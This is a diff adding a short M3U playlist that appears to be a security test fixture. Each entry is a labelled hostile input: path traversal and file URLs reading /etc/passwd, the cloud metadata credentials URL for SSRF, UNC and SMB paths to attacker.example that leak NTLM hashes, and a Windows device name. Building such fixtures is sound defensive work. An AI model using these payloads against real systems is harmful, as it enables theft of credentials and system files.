@@ -1,0 +1,13 @@
+#EXTM3U
+#EXTINF:-1,path traversal
+../../../../../../etc/passwd
+#EXTINF:-1,local file
+file:///etc/passwd
+#EXTINF:-1,cloud metadata (SSRF)
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+#EXTINF:-1,UNC path (NTLM hash leak on Windows)
+\\attacker.example\share\track.mp3
+#EXTINF:-1,SMB URL
+smb://attacker.example/share/track.mp3
+#EXTINF:-1,Windows device name
+C:\con\con
